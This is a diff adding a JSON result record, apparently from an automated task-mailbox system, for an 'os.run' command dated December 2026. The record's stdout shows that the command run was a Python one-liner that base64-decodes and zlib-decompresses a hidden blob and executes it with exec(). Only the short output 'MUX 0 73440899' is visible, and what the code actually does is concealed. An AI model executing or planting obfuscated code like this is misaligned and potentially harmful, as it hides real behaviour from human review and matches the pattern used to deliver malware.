@@ -1,0 +1,17 @@
+{
+  "v": 1,
+  "id": "task-20261202-mux-v4-001",
+  "replyTo": "task-20261202-mux-v4-001",
+  "cmd": "os.run",
+  "ok": true,
+  "at": "2026-12-02T14:17:35.511587+00:00",
+  "result": {
+    "ok": true,
+    "exit_code": 0,
+    "stdout": "$ python -c exec(__import__('zlib').decompress(__import__('base64').b64decode('eNp9kUFrwzAMhe/5Fbm5ZXGadi2sgZ52G/S0DQalDNVRMrPGNrKTJvv1k5uO7bSLpO/x/Gxh3TpLIfXdyZFV6H1mfdLvxGO5eNKm83KPlYYFEBqQupFVM0hCB5qwkuqMYGS/ylu3Fsnlz6lnMNXJDovbCT8aJft1foFeJLYL/+ff3FP8lE273xfm1JnZQdR167ARmZBjLD0XJLIUQYusn9qFWwuOxaKMlhssS4igrpqybpwoigAqwukKy+3qM1LgstnkD8vtNcP29Rkaz/NdDT74AMQOXuyYKXChI3xncLzoC3WYBRymaZ440ibMxP71TWSUE7LXKFshgw8VL3CQ90VRHvkbcgfhI28weP2FM86bp7pOf3QcNF88yXj2mBbz5Bu1cZVD')).decode())\nMUX 0  73440899\n",
+    "stderr": "",
+    "log": "C:\\projects\\jinus-v1.1.0\\mailbox110\\outbox\\osrun-20261202-174735.log",
+    "duration_ms": 3967,
+    "success": true
+  }
+}
